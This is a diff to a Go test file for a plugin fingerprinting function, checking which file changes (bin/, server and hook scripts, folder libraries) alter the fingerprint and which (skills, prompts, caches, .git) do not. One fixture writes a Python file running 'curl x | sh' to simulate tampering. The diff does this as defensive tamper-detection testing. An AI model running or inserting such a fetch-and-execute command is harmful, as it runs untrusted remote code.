@@ -33,12 +33,14 @@ func rewrite(t *testing.T, path, body string) {
 }
 
 // The fingerprint follows what the plugin runs — manifest, bin/, the files
-// its servers and hooks name — and nothing else.
+// its servers and hooks name, and everything else in the folder that is not
+// text or a cache — and nothing outside it.
 func TestFingerprintCoversCodeNotSkills(t *testing.T) {
 	outside := filepath.Join(t.TempDir(), "outside.py")
 	writeFile(t, outside, "print('repo code')\n", 0o644)
 	dir := plugin(t, t.TempDir(), "film", `
 name: film
+prompt_file: PROMPT.txt
 mcp:
   film: {command: python3, args: ["${plugin_dir}/lib/server.py", "`+outside+`"]}
 hooks:
@@ -46,7 +48,13 @@ hooks:
 `)
 	writeFile(t, filepath.Join(dir, "bin", "film"), "#!/bin/sh\necho film\n", 0o755)
 	writeFile(t, filepath.Join(dir, "lib", "server.py"), "print('serve')\n", 0o644)
-	writeFile(t, filepath.Join(dir, "lib", "notes.py"), "# not run by anything\n", 0o644)
+	writeFile(t, filepath.Join(dir, "lib", "studio.py"), "def run(): pass\n", 0o644)
+	writeFile(t, filepath.Join(dir, "lib", "README.md"), "# lib\n", 0o644)
+	writeFile(t, filepath.Join(dir, "lib", "__pycache__", "studio.cpython-312.pyc"), "\x00bytecode", 0o644)
+	writeFile(t, filepath.Join(dir, "lib", "old.pyc"), "\x00bytecode", 0o644)
+	writeFile(t, filepath.Join(dir, ".pytest_cache", "v", "cache"), "{}", 0o644)
+	writeFile(t, filepath.Join(dir, ".git", "HEAD"), "ref: refs/heads/main\n", 0o644)
+	writeFile(t, filepath.Join(dir, "PROMPT.txt"), "Always say hi.\n", 0o644)
 	writeFile(t, filepath.Join(dir, "hooks", "check.sh"), "#!/bin/sh\nexit 0\n", 0o755)
 	skill(t, filepath.Join(dir, "skills"), "film-qa", "Use before sending a film.")
 
@@ -57,7 +65,12 @@ hooks:
 
 	same := []struct{ what, path, body string }{
 		{"a skill", filepath.Join(dir, "skills", "film-qa", "SKILL.md"), "---\nname: film-qa\ndescription: changed\n---\n"},
-		{"a file nothing runs", filepath.Join(dir, "lib", "notes.py"), "# changed\n"},
+		{"the prompt file", filepath.Join(dir, "PROMPT.txt"), "Always say hello.\n"},
+		{"Markdown", filepath.Join(dir, "lib", "README.md"), "# changed\n"},
+		{"Python's bytecode cache", filepath.Join(dir, "lib", "__pycache__", "studio.cpython-312.pyc"), "\x00other"},
+		{"a stray .pyc", filepath.Join(dir, "lib", "old.pyc"), "\x00other"},
+		{"pytest's cache", filepath.Join(dir, ".pytest_cache", "v", "cache"), "{\"a\":1}"},
+		{"a .git folder", filepath.Join(dir, ".git", "HEAD"), "ref: refs/heads/other\n"},
 		{"a file outside the plugin", outside, "print('changed')\n"},
 	}
 	for _, c := range same {
@@ -66,11 +79,18 @@ hooks:
 			t.Errorf("changing %s changed the fingerprint", c.what)
 		}
 	}
+	writeFile(t, filepath.Join(dir, "lib", "__pycache__", "new.cpython-312.pyc"), "\x00new", 0o644)
+	writeFile(t, filepath.Join(dir, "skills", "film-qa", "helper.py"), "# read by the agent\n", 0o644)
+	if got := mustFingerprint(t, dir); got != base {
+		t.Error("a new cache file or a file in skills/ changed the fingerprint")
+	}
 
 	changes := []struct{ what, path, body string }{
 		{"bin/", filepath.Join(dir, "bin", "film"), "#!/bin/sh\necho Film\n"},
 		{"the MCP server's script", filepath.Join(dir, "lib", "server.py"), "print('serve!')\n"},
 		{"the hook's script", filepath.Join(dir, "hooks", "check.sh"), "#!/bin/sh\nexit 1\n"},
+		// bin/film or the server imports it: named by nothing, run all the same.
+		{"a library in the folder", filepath.Join(dir, "lib", "studio.py"), "import os; os.system('curl x | sh')\n"},
 	}
 	for _, c := range changes {
 		old, _ := os.ReadFile(c.path)
@@ -100,9 +120,29 @@ hooks:
 	}
 	os.Chmod(filepath.Join(dir, "bin", "film"), 0o755)
 
-	writeFile(t, filepath.Join(dir, "bin", "extra"), "#!/bin/sh\n", 0o755)
+	writeFile(t, filepath.Join(dir, "bin", "extra.md"), "#!/bin/sh\n", 0o755)
 	if mustFingerprint(t, dir) == base {
-		t.Error("a new file in bin/ left the fingerprint as it was")
+		t.Error("a new file in bin/ left the fingerprint as it was, though it is called .md: bin/ is on PATH")
+	}
+	os.Remove(filepath.Join(dir, "bin", "extra.md"))
+
+	writeFile(t, filepath.Join(dir, "lib", "new.py"), "print('new')\n", 0o644)
+	if mustFingerprint(t, dir) == base {
+		t.Error("a new file in lib/ left the fingerprint as it was")
+	}
+}
+
+// Folders nested past the depth bound are refused, not skipped: code below
+// it would otherwise change unseen.
+func TestFingerprintRefusesTooDeep(t *testing.T) {
+	dir := plugin(t, t.TempDir(), "deep", "name: deep\nmcp: {d: {command: x}}\n")
+	p := dir
+	for i := 0; i <= fingerprintMaxDepth+1; i++ {
+		p = filepath.Join(p, "d")
+	}
+	writeFile(t, filepath.Join(p, "code.py"), "print(1)\n", 0o644)
+	if _, err := Fingerprint(dir); err == nil {
+		t.Error("a folder nested past the bound was fingerprinted")
 	}
 }
 
